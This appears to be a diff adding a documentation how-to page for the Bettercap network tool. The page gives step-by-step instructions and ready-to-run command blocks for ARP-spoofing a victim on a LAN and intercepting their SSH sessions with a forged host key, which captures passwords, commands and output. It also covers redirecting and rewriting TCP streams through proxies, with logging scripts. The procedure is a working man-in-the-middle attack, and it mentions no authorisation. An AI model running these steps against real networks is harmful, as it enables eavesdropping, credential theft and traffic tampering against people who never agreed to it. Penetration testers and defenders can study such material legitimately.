@@ -1,0 +1,196 @@
+---
+title: "How to Intercept SSH and TCP Traffic"
+description: "Intercept SSH sessions and TCP streams with Bettercap ssh.proxy, tcp.proxy and any.proxy, attach ES5 scripts, and redirect traffic to local or external proxies."
+sidebar:
+  hidden: true
+howto:
+  category: network
+  kind: procedure
+  modules: [ssh.proxy, tcp.proxy, any.proxy, arp.spoof]
+  difficulty: advanced
+  time: "30 min"
+  duration: PT30M
+  requirements:
+    - Bettercap 2.43.0 running as root on Linux or macOS
+    - An IPv4 target host on the same subnet with a known SSH or TCP service
+    - A local listener for tcp.tunnel or an external proxy such as Burp on 127.0.0.1:8080
+    - The victim client able to reach the intercepted destination port
+  reference: Bettercap 2.43.0
+  order: 90
+  steps:
+    - name: Step 1 — Put target traffic through ARP MITM
+      text: Set arp.spoof.targets, enable full-duplex ARP spoofing and start the desired proxy before arp.spoof so port redirection is installed first.
+    - name: Step 2 — Intercept SSH with ssh.proxy
+      text: Start ssh.proxy with an explicit ssh.address or leave it empty for automatic original-destination detection, then connect from the victim and watch the session.
+    - name: Step 3 — Attach a JavaScript logger to SSH
+      text: Set ssh.proxy.script to an ES5 file defining onSSHData, which receives the session ID, direction and byte array for each channel chunk.
+    - name: Step 4 — Redirect a TCP service with tcp.proxy
+      text: Set tcp.address and tcp.port to the real service, configure the tunnel to a local listener, and start tcp.proxy for stream redirection.
+    - name: Step 5 — Script TCP stream data
+      text: Point tcp.proxy.script at an ES5 file defining onData to log or modify byte arrays passing between client and server.
+    - name: Step 6 — Route HTTP to an external proxy with any.proxy
+      text: Configure any.proxy.dst_address and dst_port for an external proxy such as Burp and start any.proxy instead of a built-in HTTP proxy.
+    - name: Step 7 — Verify traffic and stop interception
+      text: Check events.show for session logs, then stop any.proxy, tcp.proxy, ssh.proxy and arp.spoof to restore original routing.
+---
+
+Bettercap covers non-HTTP interception with three proxy modules. `ssh.proxy` terminates the client's SSH connection, presents its own host key, and opens a separate connection to the destination so credentials, commands and output pass through. `tcp.proxy` redirects a chosen address and port into a byte-stream proxy or local tunnel. `any.proxy` hands matched traffic to an external proxy such as a local Burp listener.
+
+All three need a man-in-the-middle position. Full-duplex ARP spoofing supplies it on a switched LAN by poisoning victim and gateway caches. Start the proxy before the spoofer so iptables redirection rules exist first. SSH auto-destination works on Linux through `SO_ORIGINAL_DST` and macOS through the `pf` state table. Run Bettercap as root. Keep one target and reachable service ready to verify each path.
+
+## Step 1 — Put target traffic through ARP MITM
+
+Set the victim and enable full-duplex spoofing so return traffic also passes through the Bettercap host. Configure the spoofer here, then start the proxy before `arp.spoof` in the next step so redirection rules exist first.
+
+**Bettercap session**
+```text
+set arp.spoof.targets 192.168.1.50
+set arp.spoof.fullduplex true
+```
+
+This example uses `192.168.1.50`; replace it with the victim IP, MAC, range or alias. Stop the previous proxy before switching modules on the same port.
+
+**Checkpoint:** `arp.spoof.targets` and full-duplex spoofing are configured, ready for the proxy and spoofer start sequence.
+
+## Step 2 — Intercept SSH with ssh.proxy
+
+Start `ssh.proxy` with `ssh.address` empty to derive the original destination per connection, or set `ssh.address` to forward every intercepted connection to one fixed host. The proxy listens on `ssh.proxy.port` (default `2222`), redirects `ssh.port` (default `22`), and generates an ephemeral ECDSA P-256 host key unless `ssh.proxy.hostkey` names a PEM private key.
+
+**Bettercap session**
+```text
+set ssh.port 22
+set ssh.proxy.port 2222
+set ssh.proxy.script ./ssh-log.js
+ssh.proxy on
+arp.spoof on
+```
+
+For a single destination, add `set ssh.address 192.168.1.10` before starting. The victim sees a host key change, so a client that pins the server key refuses the session. With password authentication the proxy captures sign-in data and logs commands and output.
+
+**Checkpoint:** the victim's SSH client connects through the proxy and Bettercap shows session activity. A host key warning confirms SSH termination.
+
+## Step 3 — Attach a JavaScript logger to SSH
+
+`ssh.proxy.script` runs an ES5 JavaScript file. Declare `onSSHData(sessionID, direction, data)` to receive each chunk: `sessionID` identifies the session, `direction` is `client->server` or `server->client`, and `data` is a byte array. Returning the data keeps the session unchanged; returning a modified buffer replaces it.
+
+**JavaScript file**
+```js
+function onSSHData(sessionID, direction, data) {
+  log(sessionID + " " + direction + ": " + data.length + " bytes");
+  return data;
+}
+```
+
+Set `set ssh.proxy.script ./ssh-log.js` before `ssh.proxy on`, and restart after edits. The interpreter is limited to ES5: no `for/of`, typed arrays or classes.
+
+**Checkpoint:** each SSH channel chunk produces a log line with the session ID, direction and byte count.
+
+## Step 4 — Redirect a TCP service with tcp.proxy
+
+`tcp.proxy` handles arbitrary TCP streams. `tcp.address` is mandatory and names the real destination; `tcp.port` selects the intercepted port. The proxy binds `tcp.proxy.address` and `tcp.proxy.port` (default `8443`) and can forward to a local endpoint with `tcp.tunnel.address` and `tcp.tunnel.port`.
+
+The docs example redirects MySQL traffic from a spoofed host to a local MySQL endpoint:
+
+**Bettercap session**
+```text
+set tcp.address 93.184.216.34
+set tcp.port 3306
+set tcp.proxy.port 8443
+set tcp.tunnel.address 127.0.0.1
+set tcp.tunnel.port 3306
+tcp.proxy on
+```
+
+Replace `93.184.216.34` with the real server IP. The `tcp.tunnel` values point at the local listener receiving the redirect; without `tcp.tunnel.address`, traffic goes to the original destination.
+
+**Checkpoint:** connections to the real address on port `3306` reach the local endpoint on `127.0.0.1:3306` through `tcp.proxy`.
+
+## Step 5 — Script TCP stream data
+
+Set `tcp.proxy.script` to log or modify stream bytes. `onData(from, to, data)` receives a byte array; return it to keep the stream, modify bytes in place, or return a new integer array on supported builds. TCP is a byte stream, so boundaries depend on the application protocol.
+
+**JavaScript file**
+```js
+function onData(from, to, data) {
+  log(from + " -> " + to + ": " + data.length + " bytes");
+  return data;
+}
+```
+
+Set it before starting:
+
+**Bettercap session**
+```text
+set tcp.proxy.script ./tcp-log.js
+tcp.proxy on
+```
+
+The docs change a byte with `data[0] = "a".charCodeAt()` and return the array to override the buffer. Returning `null` or nothing leaves it unchanged.
+
+**Checkpoint:** the TCP session completes and the script logs byte counts for both directions.
+
+## Step 6 — Route HTTP to an external proxy with any.proxy
+
+`any.proxy` redirects selected traffic to an external proxy listener using `any.proxy.dst_address` and `any.proxy.dst_port` (default `8080`), filtered by `any.proxy.iface`, `any.proxy.protocol` (default `TCP`), `any.proxy.src_address` and `any.proxy.src_port` (default `80`). The docs example sends HTTP traffic to a local Burp instance.
+
+**Bettercap session**
+```text
+set any.proxy.dst_address 127.0.0.1
+set any.proxy.dst_port 8080
+set any.proxy.protocol TCP
+set any.proxy.src_port 80
+any.proxy on
+```
+
+The docs one-liner only sets `any.proxy.dst_address 127.0.0.1` and starts `any.proxy on`, relying on defaults for port `8080`, TCP and source port `80`. Set `any.proxy.iface` explicitly with multiple interfaces.
+
+**Checkpoint:** traffic for port `80` appears in the external proxy's listener logs.
+
+## Step 7 — Verify traffic and stop interception
+
+Read session activity with `events.show`. Then stop the external or stream proxy, the SSH proxy if used, and ARP spoofing.
+
+**Bettercap session**
+```text
+events.show 30
+any.proxy off
+tcp.proxy off
+ssh.proxy off
+arp.spoof off
+```
+
+Turn off only the modules you started. Stopping `arp.spoof` restores the target's ARP cache unless `arp.spoof.skip_restore` is `true`.
+
+**Checkpoint:** `events.show` contains session logs, the proxy modules report stopped, and the victim reaches the destination directly.
+
+## Choosing between the proxies
+
+| Proxy | Traffic | Script callback | Destination control |
+| --- | --- | --- | --- |
+| `ssh.proxy` | SSH sessions on `ssh.port` | `onSSHData(sessionID, direction, data)` | Auto via `SO_ORIGINAL_DST` or `pf`, or fixed `ssh.address` |
+| `tcp.proxy` | Raw TCP on one address and port | `onData(from, to, data)` | Mandatory `tcp.address`; optional `tcp.tunnel.*` |
+| `any.proxy` | Selected source port to an external listener | None; external proxy handles logic | `any.proxy.dst_address`, `dst_port`, `iface`, `protocol` |
+
+## Troubleshooting
+
+| Symptom | Cause | Fix |
+| --- | --- | --- |
+| SSH client rejects the connection immediately | Client pins the server's host key or refuses the changed key | Use a client without key pinning or provide a trusted `ssh.proxy.hostkey` PEM |
+| SSH fails during automatic destination lookup | Platform cannot resolve original destination or no redirect rule | Set `ssh.address` explicitly to the real SSH server |
+| TCP proxy starts but no traffic appears | Wrong `tcp.address`/`tcp.port` or ARP spoof not full duplex | Match the real destination and set `arp.spoof.fullduplex true` |
+| Tunnel connection refused | Local listener for `tcp.tunnel.address`/`port` is not running | Start the local service or correct `tcp.tunnel.port` |
+| External proxy sees no traffic | Listener not running or wrong `any.proxy.dst_port`/`src_port` | Start listener on `dst_address:dst_port` and match the intercepted port |
+| Script callbacks not firing | Script set after proxy startup | Set parameters before `on`, or stop and restart the proxy |
+
+## Related guides
+
+- [How to Sniff Passwords and Hashes on a Network](/how-to/network/sniff-passwords-and-hashes/)
+- [How to Steal Files with a Rogue MySQL Server](/how-to/network/rogue-mysql-file-theft/)
+- [All network how-tos](/how-to/network/)
+
+## Reference
+
+- [ssh.proxy reference](/modules/ethernet/proxies/sshproxy/)
+- [tcp.proxy reference](/modules/ethernet/proxies/tcpproxy/)
+- [any.proxy reference](/modules/ethernet/proxies/anyproxy/)
+- [Event stream events](/modules/core/eventsstream/)
